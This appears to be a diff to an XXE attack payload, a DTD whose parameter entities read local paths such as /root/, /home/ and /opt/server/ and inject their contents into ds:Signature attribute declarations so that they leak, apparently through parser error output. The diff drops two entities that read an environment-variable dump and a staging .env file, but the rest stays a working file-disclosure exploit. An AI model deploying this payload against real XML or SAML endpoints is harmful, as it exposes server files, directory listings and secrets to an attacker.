@@ -1,5 +1,3 @@
-<!ENTITY % t1 SYSTEM "file:///opt/out/container-state/20261217210034UTC/environment_variables">
-<!ENTITY % t2 SYSTEM "file:///opt/staging/.env">
 <!ENTITY % x1 SYSTEM "file:///opt/server/">
 <!ENTITY % x2 SYSTEM "file:///opt/server/etc/">
 <!ENTITY % x3 SYSTEM "file:///opt/server/server/">
@@ -17,7 +15,7 @@
 <!ENTITY % x15 SYSTEM "file:///root/">
 <!ENTITY % x16 SYSTEM "file:///home/">
 <!ENTITY % x17 SYSTEM "file:///tmp/">
-<!ENTITY % eval "<!ATTLIST ds:Signature xmlns:t1 CDATA 'T1: %t1;' xmlns:t2 CDATA 'T2: %t2;' xmlns:x1 CDATA 'X1: %x1;' xmlns:x2 CDATA 'X2: %x2;' xmlns:x3 CDATA 'X3: %x3;' xmlns:x4 CDATA 'X4: %x4;' xmlns:x5 CDATA 'X5: %x5;' xmlns:x6 CDATA 'X6: %x6;' xmlns:x7 CDATA 'X7: %x7;' xmlns:x8 CDATA 'X8: %x8;' xmlns:x9 CDATA 'X9: %x9;' xmlns:x10 CDATA 'X10: %x10;' xmlns:x11 CDATA 'X11: %x11;' xmlns:x12 CDATA 'X12: %x12;' xmlns:x13 CDATA 'X13: %x13;' xmlns:x14 CDATA 'X14: %x14;' xmlns:x15 CDATA 'X15: %x15;' xmlns:x16 CDATA 'X16: %x16;' xmlns:x17 CDATA 'X17: %x17;'>">
+<!ENTITY % eval "<!ATTLIST ds:Signature xmlns:x1 CDATA 'X1: %x1;' xmlns:x2 CDATA 'X2: %x2;' xmlns:x3 CDATA 'X3: %x3;' xmlns:x4 CDATA 'X4: %x4;' xmlns:x5 CDATA 'X5: %x5;' xmlns:x6 CDATA 'X6: %x6;' xmlns:x7 CDATA 'X7: %x7;' xmlns:x8 CDATA 'X8: %x8;' xmlns:x9 CDATA 'X9: %x9;' xmlns:x10 CDATA 'X10: %x10;' xmlns:x11 CDATA 'X11: %x11;' xmlns:x12 CDATA 'X12: %x12;' xmlns:x13 CDATA 'X13: %x13;' xmlns:x14 CDATA 'X14: %x14;' xmlns:x15 CDATA 'X15: %x15;' xmlns:x16 CDATA 'X16: %x16;' xmlns:x17 CDATA 'X17: %x17;'>">
 %eval;
 <!ATTLIST ds:Signature Id ID #IMPLIED>
 <!ATTLIST ds:Transform :Algorithm CDATA "http://www.w3.org/TR/1999/REC-xpath-19991116">
